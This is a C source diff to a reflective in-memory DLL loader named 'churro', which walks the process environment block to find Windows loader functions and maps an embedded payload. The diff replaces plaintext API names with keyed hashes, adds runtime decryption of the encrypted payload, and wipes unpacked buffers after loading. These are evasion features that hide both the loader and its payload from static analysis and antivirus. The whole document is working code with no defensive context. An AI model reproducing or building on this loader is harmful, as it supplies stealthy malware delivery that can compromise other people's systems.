@@ -49,8 +49,12 @@ enum { PAGE_NOACCESS = 1, PAGE_READONLY = 2, PAGE_READWRITE = 4,
 struct config {
   u8 magic[8];
   u32 version, flags, packed_len, raw_len, export_rva, reserved;
+  u64 hash_iv;
+  u8 key[16], counter[16];
+  u64 decode_len;
+  u64 hashes[11];
 };
-_Static_assert(sizeof(struct config) == 32, "config layout");
+_Static_assert(sizeof(struct config) == 168, "config layout");
 #ifdef CHURRO_TEST
 #define CONFIG_ATTRIBUTES
 #define START_ATTRIBUTES
@@ -60,12 +64,13 @@ _Static_assert(sizeof(struct config) == 32, "config layout");
 #endif
 /* volatile prevents the compiler from substituting unpatched initial values. */
 static const volatile struct config config CONFIG_ATTRIBUTES = {
-      {'C','H','U','R','R','O','0','1'}, 1, 0, 0, 0, 0, 0
+      {'C','H','U','R','R','O','0','1'}, 2, 0, 0, 0, 0, 0,
+      0, {0}, {0}, 0, {0}
     };
 /* The linker defines an incomplete array immediately after config. Do not
  * derive this pointer by stepping past the fixed-size config C object: LLVM
  * can treat subsequent reads as out-of-bounds and delete the entire decoder. */
-extern const u8 churro_payload[] __attribute__((visibility("hidden")));
+extern u8 churro_payload[] __attribute__((visibility("hidden")));
 
 struct ansi_string { u16 length, capacity; char *buffer; };
 struct unicode_string { u16 length, capacity; u16 *buffer; };
@@ -107,15 +112,15 @@ void *memset(void *d, int c, size_t n) {
   return d;
 }
 
-static u16 read16(const void *p) {
-  const u8 *v = p; return (u16)v[0] | ((u16)v[1] << 8);
+static u16 read16(const volatile void *p) {
+  const volatile u8 *v = p; return (u16)v[0] | ((u16)v[1] << 8);
 }
-static u32 read32(const void *p) {
-  const u8 *v = p;
+static u32 read32(const volatile void *p) {
+  const volatile u8 *v = p;
   return (u32)v[0] | ((u32)v[1] << 8) | ((u32)v[2] << 16) | ((u32)v[3] << 24);
 }
-static u64 read64(const void *p) {
-  const u8 *v = p; return (u64)read32(v) | ((u64)read32(v + 4) << 32);
+static u64 read64(const volatile void *p) {
+  const volatile u8 *v = p; return (u64)read32(v) | ((u64)read32(v + 4) << 32);
 }
 static uptr readptr(const void *p) {
 #if IS_64
@@ -145,17 +150,37 @@ static int string_len(const u8 *b, u32 size, u32 off, u32 limit, u32 *length) {
   }
   return 0;
 }
-static int equal_name(const u8 *b, u32 length, const char *wanted, int insensitive) {
-  for (u32 i = 0; i < length; ++i) {
-    u8 a = b[i], c = (u8)wanted[i];
-    if (!c) return 0;
-    if (insensitive) {
-      if (a >= 'A' && a <= 'Z') a += 'a' - 'A';
-      if (c >= 'A' && c <= 'Z') c += 'a' - 'A';
-    }
-    if (a != c) return 0;
+static u32 rotate_left(u32 v, u32 n) { return (v << n) | (v >> (32 - n)); }
+static u32 rotate_right(u32 v, u32 n) { return (v >> n) | (v << (32 - n)); }
+static u64 hash_cipher(const u8 *key, u64 input) {
+  u32 k[4] = {read32(key), read32(key + 4), read32(key + 8), read32(key + 12)};
+  u32 w0 = (u32)input, w1 = (u32)(input >> 32);
+  for (u32 i = 0; i < 27; ++i) {
+    w0 = (rotate_right(w0, 3) + w1) ^ k[0];
+    w1 = rotate_left(w1, 13) ^ w0;
+    u32 t = k[3];
+    k[3] = (rotate_right(k[1], 3) + k[0]) ^ i;
+    k[0] = rotate_left(k[0], 13) ^ k[3];
+    k[1] = k[2]; k[2] = t;
   }
-  return !wanted[length];
+  return ((u64)w1 << 32) | w0;
+}
+static u64 name_hash(const u8 *name, int insensitive, u64 iv) {
+  u8 block[16];
+  u64 h = iv;
+  u32 length = 0, pos = 0;
+  for (;;) {
+    u8 c = name[length];
+    if (insensitive && c >= 'A' && c <= 'Z') c += 'a' - 'A';
+    if (!c || length == 64) break;
+    block[pos++] = c; ++length;
+    if (pos == 16) { h ^= hash_cipher(block, h); pos = 0; }
+  }
+  for (u32 i = pos; i < 16; ++i) block[i] = 0;
+  block[pos] = 0x80;
+  if (pos >= 12) { h ^= hash_cipher(block, h); for (u32 i = 0; i < 16; ++i) block[i] = 0; }
+  write32(block + 12, length * 8);
+  return h ^ hash_cipher(block, h);
 }
 
 static void *get_peb(void) {
@@ -187,7 +212,7 @@ static int os_export_directory(u8 *base, u32 *size, u32 *rva, u32 *len) {
   *len = read32(opt + (IS_64 ? 116 : 100));
   return *rva && *len >= 40 && in_range(*rva, *len, *size);
 }
-static void *find_os_module(const char *name) {
+static void *find_os_module(u64 wanted, u64 iv) {
   u8 *peb = get_peb();
   if (!peb) return 0;
   u8 *ldr = (u8 *)readptr(peb + (IS_64 ? 0x18 : 0x0c));
@@ -200,13 +225,13 @@ static void *find_os_module(const char *name) {
     if (base && os_export_directory(base, &size, &rva, &len)) {
       u32 nrva = read32(base + rva + 12);
       if (string_len(base, size, nrva, 256, &namelen) &&
-          equal_name(base + nrva, namelen, name, 1)) return base;
+          name_hash(base + nrva, 1, iv) == wanted) return base;
     }
     node = (u8 *)readptr(node);
   }
   return 0;
 }
-static void *os_export(u8 *base, const char *name) {
+static void *os_export(struct api *a, u8 *base, u64 wanted, u64 iv) {
   u32 size, rva, len;
   if (!os_export_directory(base, &size, &rva, &len)) return 0;
   const u8 *exp = base + rva;
@@ -218,11 +243,17 @@ static void *os_export(u8 *base, const char *name) {
   for (u32 i = 0; i < names; ++i) {
     u32 nrva = read32(base + nt + i * 4), namelen;
     if (!string_len(base, size, nrva, 65535, &namelen)) return 0;
-    if (!equal_name(base + nrva, namelen, name, 0)) continue;
+    if (name_hash(base + nrva, 0, iv) != wanted) continue;
     u32 ordinal = read16(base + ot + i * 2);
     if (ordinal >= funcs) return 0;
     u32 address = read32(base + ft + ordinal * 4);
-    if (!address || address >= size || (address >= rva && address - rva < len)) return 0;
+    if (!address || address >= size) return 0;
+    if (address >= rva && address - rva < len) {
+      if (!a || !a->proc) return 0;
+      void *resolved = 0;
+      if (a->proc(base, 0, read32(exp + 16) + ordinal, &resolved) < 0) return 0;
+      return resolved;
+    }
     return base + address;
   }
   return 0;
@@ -245,30 +276,30 @@ static void *load_module(struct api *a, const u8 *name, u32 length) {
   if (a->load(0, 0, &s, &module) < 0) return 0;
   return module;
 }
-#define RESOLVE(a, module, field, type, name) \
-  (a)->field = (type)get_proc((a), (module), name, sizeof(name) - 1, 0)
+#define RESOLVE(a, module, field, type, index) \
+  (a)->field = (type)os_export((a), (module), config.hashes[index], config.hash_iv)
 
 static int bootstrap(struct api *a) {
   memset(a, 0, sizeof(*a));
-  u8 *ntdll = find_os_module("ntdll.dll");
+  u8 *ntdll = find_os_module(config.hashes[0], config.hash_iv);
   if (!ntdll) return 0;
-  a->load = (ldr_load_fn)os_export(ntdll, "LdrLoadDll");
-  a->proc = (ldr_proc_fn)os_export(ntdll, "LdrGetProcedureAddress");
-  a->unload = (ldr_unload_fn)os_export(ntdll, "LdrUnloadDll");
+  a->load = (ldr_load_fn)os_export(0, ntdll, config.hashes[2], config.hash_iv);
+  a->proc = (ldr_proc_fn)os_export(0, ntdll, config.hashes[3], config.hash_iv);
+  a->unload = (ldr_unload_fn)os_export(0, ntdll, config.hashes[4], config.hash_iv);
   if (!a->load || !a->proc || !a->unload) return 0;
-  void *kernel = find_os_module("kernel32.dll");
+  void *kernel = find_os_module(config.hashes[1], config.hash_iv);
   if (!kernel) {
     kernel = load_module(a, (const u8 *)"kernel32.dll", 12);
     a->kernel_ref = kernel;
   }
   if (!kernel) return 0;
-  RESOLVE(a, kernel, alloc, alloc_fn, "VirtualAlloc");
-  RESOLVE(a, kernel, free, free_fn, "VirtualFree");
-  RESOLVE(a, kernel, protect, protect_fn, "VirtualProtect");
-  RESOLVE(a, kernel, flush, flush_fn, "FlushInstructionCache");
+  RESOLVE(a, kernel, alloc, alloc_fn, 5);
+  RESOLVE(a, kernel, free, free_fn, 6);
+  RESOLVE(a, kernel, protect, protect_fn, 7);
+  RESOLVE(a, kernel, flush, flush_fn, 8);
 #if IS_64
-  RESOLVE(a, ntdll, add_table, add_table_fn, "RtlAddFunctionTable");
-  RESOLVE(a, ntdll, delete_table, delete_table_fn, "RtlDeleteFunctionTable");
+  RESOLVE(a, ntdll, add_table, add_table_fn, 9);
+  RESOLVE(a, ntdll, delete_table, delete_table_fn, 10);
   if (!a->add_table || !a->delete_table) return 0;
 #endif
   return a->alloc && a->free && a->protect && a->flush;
@@ -345,6 +376,31 @@ static u32 crc32(const u8 *b, u32 len) {
     for (u32 j = 0; j < 8; ++j) crc = (crc >> 1) ^ (0xedb88320u & (0u - (crc & 1)));
   }
   return ~crc;
+}
+static void payload_block(const volatile u8 *key, u8 *block) {
+  u32 w[4] = {read32(block), read32(block + 4), read32(block + 8), read32(block + 12)};
+  u32 k[4] = {read32(key), read32(key + 4), read32(key + 8), read32(key + 12)};
+  for (u32 i = 0; i < 4; ++i) w[i] ^= k[i];
+  for (u32 i = 0; i < 20; ++i) {
+    w[0] += w[1]; w[1] = rotate_left(w[1], 4) ^ w[0];
+    w[2] += w[3]; w[3] = rotate_left(w[3], 4) ^ w[2];
+    w[2] += w[1]; w[0] = rotate_right(w[0], 16) + w[3];
+    w[3] = rotate_left(w[3], 23) ^ w[0];
+    w[1] = rotate_right(w[1], 22) ^ w[2]; w[2] = rotate_left(w[2], 11);
+  }
+  for (u32 i = 0; i < 4; ++i) write32(block + i * 4, w[i] ^ k[i]);
+}
+static void payload_crypt(const volatile u8 *key, const volatile u8 *initial, u8 *data, u32 length) {
+  u8 counter[16], stream[16];
+  for (u32 i = 0; i < 16; ++i) counter[i] = initial[i];
+  while (length) {
+    for (u32 i = 0; i < 16; ++i) stream[i] = counter[i];
+    payload_block(key, stream);
+    u32 n = length < 16 ? length : 16;
+    for (u32 i = 0; i < n; ++i) { *data ^= stream[i]; ++data; }
+    length -= n;
+    for (u32 i = 16; i-- > 0;) if (++counter[i]) break;
+  }
 }
 static int depack_ap32(const u8 *src, u32 size, u8 *dst, u32 length) {
   if (size < 24 || read32(src) != 0x32335041 || read32(src + 16) != length) return 0;
@@ -533,21 +589,27 @@ START_ATTRIBUTES
 u32 ENTRY_ABI churro_start(void) {
   if (config.magic[0] != 'C' || config.magic[1] != 'H' || config.magic[2] != 'U' ||
       config.magic[3] != 'R' || config.magic[4] != 'R' || config.magic[5] != 'O' ||
-      config.magic[6] != '0' || config.magic[7] != '1' || config.version != 1 ||
-      config.flags > 1 || config.reserved || !config.packed_len || !config.raw_len ||
+      config.magic[6] != '0' || config.magic[7] != '1' || config.version != 2 ||
+      config.flags > 3 || config.reserved || !config.packed_len || !config.raw_len ||
       config.packed_len > MAX_IMAGE || config.raw_len > MAX_IMAGE ||
-      (!(config.flags & 1) && config.packed_len != config.raw_len)) return BAD_CONFIG;
+      (!(config.flags & 1) && config.packed_len != config.raw_len) ||
+      ((config.flags & 2) && (config.decode_len < 168 || config.decode_len > MAX_IMAGE)) ||
+      (!(config.flags & 2) && config.decode_len)) return BAD_CONFIG;
   struct api a;
   if (!bootstrap(&a)) {
     if (a.kernel_ref && a.unload) a.unload(a.kernel_ref);
     return BOOTSTRAP;
   }
   const u8 *raw = churro_payload;
+  if (config.flags & 2) payload_crypt(config.key, config.counter, (u8 *)raw, config.packed_len);
   u8 *unpacked = 0, *image = 0;
   void **modules = 0;
   void *function_table = 0;
   u32 count = 0, status = OK, raw_len = config.raw_len;
   struct pe p;
+  if ((config.flags & 2) && !a.flush((void *)(uptr)-1, (const void *)churro_start, (size_t)config.decode_len)) {
+    status = PROTECTION; goto done;
+  }
   if (config.flags & 1) {
     unpacked = a.alloc(0, raw_len, MEM_COMMIT_RESERVE, PAGE_READWRITE);
     if (!unpacked) { status = ALLOCATION; goto done; }
@@ -589,6 +651,14 @@ u32 ENTRY_ABI churro_start(void) {
 #endif
   if (!tls_callbacks(image, &p)) { status = TLS; goto done; }
   if (p.entry && !((dllmain_fn)(image + p.entry))(image, 1, 0)) { status = DLL_INIT; goto done; }
+  if (modules) {
+    memset(modules, 0, MAX_MODULES * sizeof(void *));
+    a.free(modules, 0, MEM_RELEASE); modules = 0;
+  }
+  if (unpacked) {
+    memset(unpacked, 0, raw_len);
+    a.free(unpacked, 0, MEM_RELEASE); unpacked = 0;
+  }
   ((export_fn)(image + config.export_rva))();
   /* Successful DLLs, dependencies and unwind registration stay resident:
    * Go/Rust runtimes can retain threads and callbacks after this return. */
@@ -598,8 +668,8 @@ done:
     while (count) a.unload(modules[--count]);
     if (image) a.free(image, 0, MEM_RELEASE);
   }
-  if (modules) a.free(modules, 0, MEM_RELEASE);
-  if (unpacked) a.free(unpacked, 0, MEM_RELEASE);
+  if (modules) { memset(modules, 0, MAX_MODULES * sizeof(void *)); a.free(modules, 0, MEM_RELEASE); }
+  if (unpacked) { memset(unpacked, 0, raw_len); a.free(unpacked, 0, MEM_RELEASE); }
   if (a.kernel_ref) a.unload(a.kernel_ref);
   return status;
 }
